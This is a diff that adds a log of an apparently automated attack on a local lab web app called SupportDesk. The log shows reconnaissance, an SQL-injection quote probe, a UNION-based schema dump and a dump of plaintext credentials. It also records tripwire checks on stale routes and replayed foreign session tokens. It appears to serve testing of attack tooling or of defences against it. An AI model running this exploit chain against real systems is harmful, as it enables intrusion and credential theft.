@@ -1,0 +1,72 @@
+==== Target Y = http://127.0.0.1:8092  RECON start 03:19:13 ====
+--- REQ1: GET / base ---
+HTTP/1.1 200 OK
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:19:13 GMT
+Host: target_v2b:80
+Date: Mon, 02 Nov 2026 03:19:13 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Set-Cookie: SID=cb1036a48dbfa73e514b30941bcf3d2c; Path=/; HttpOnly; SameSite=Lax
+Content-Length: 170
+
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_87fc9db8=s_86a1eebb&s_ab4109c1=1'>user s_86a1eebb</a></li><li><a href='?s_87fc9db8=s_6ecb6d4f'>s_6ecb6d4f</a></li></ul>
+--- REQ2: user id=1 ---
+<h2>Details</h2><pre>Adam Admin
+</pre>
+--- REQ3: guestbook ---
+<h2>Guestbook</h2><form method='post'><input name='s_d2603af3'><button>post</button></form><div class='msg'>spfix_a7e34507</div>
+--- REQ4: quote probe id=1' ---
+<h2>Details</h2><pre><br />
+<b>Fatal error</b>:  Uncaught PDOException: SQLSTATE[HY000]: General error: 1 unrecognized token: &quot;'1''&quot; in /app/public/app/handlers/record.php:17
+Stack trace:
+#0 /app/public/app/handlers/record.php(17): PDO-&gt;query('SELECT first_na...')
+#1 /app/public/index.php(32): render_record(Object(PDO), '1'')
+#2 {main}
+  thrown in <b>/app/public/app/handlers/record.php</b> on line <b>17</b><br />
+
+--- REQ5: UNION 2-col schema dump ---
+<h2>Details</h2><pre>messages CREATE TABLE messages (s_ab4109c1 INTEGER PRIMARY KEY AUTOINCREMENT, s_d2603af3 TEXT)
+sqlite_sequence CREATE TABLE sqlite_sequence(name,seq)
+users CREATE TABLE users (s_ab4109c1 INTEGER PRIMARY KEY, username TEXT, password TEXT, first_name TEXT, last_name TEXT)
+</pre>
+--- REQ6: full cred dump (real id col) ---
+<h2>Details</h2><pre>1:admin:admin Adam Admin
+2:gordonb:abc123 Gordon Brown
+3:smithy:password Bob Smith
+</pre>
+--- REQ7: TRIPWIRE - foreign/stale route ?page=users ---
+HTTP/1.1 404 Not Found
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:19:31 GMT
+Host: target_v2b:80
+Date: Mon, 02 Nov 2026 03:19:31 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 9
+
+not found
+--- REQ8: does my session still work after stale hit? ---
+<h2>Details</h2><pre>Adam Admin
+</pre>
+--- REQ9: TRIPWIRE - FOREIGN session token s_fa78bdbb=s_11caa9e1 replayed with MY cookie ---
+HTTP/1.1 404 Not Found
+Server: BaseHTTP/0.6 Python/3.12.16
+Date: Mon, 02 Nov 2026 03:19:50 GMT
+Host: target_v2b:80
+Date: Mon, 02 Nov 2026 03:19:50 GMT
+X-Powered-By: PHP/8.3.36
+Content-type: text/html; charset=UTF-8
+Content-Length: 9
+
+not found
+--- REQ10: does my session STILL work after foreign-token replay? ---
+<h2>Details</h2><pre>Adam Admin
+</pre>
+--- REQ11: ADAPT re-map cost on fresh session (recon+exploit) ---
+re-mapped in 1 request: sel=s_59717db9 userpage=s_d885cafb idparam=s_fce71dfd
+<h2>Details</h2><pre>admin admin
+gordonb abc123
+smithy password
+</pre>
+ATTACK Y end 03:19:50
